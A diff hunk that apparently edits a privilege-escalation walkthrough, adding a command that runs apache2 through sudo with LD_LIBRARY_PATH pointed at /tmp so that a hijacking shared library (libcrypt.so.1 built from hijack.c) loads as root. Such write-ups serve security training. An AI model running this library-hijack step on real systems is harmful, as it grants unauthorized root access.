@@ -81,7 +81,9 @@ gcc -shared -fPIC hijack.c -o /tmp/libcrypt.so.1
 </p>
 
 Run `apache2` via sudo with our library path injected i.e in `/tmp` :
-
+```
+sudo LD_LIBRARY_PATH=/tmp /usr/sbin/apache2 -f /etc/apache2/apache2.conf -d /etc/apache2
+```
 
 
 
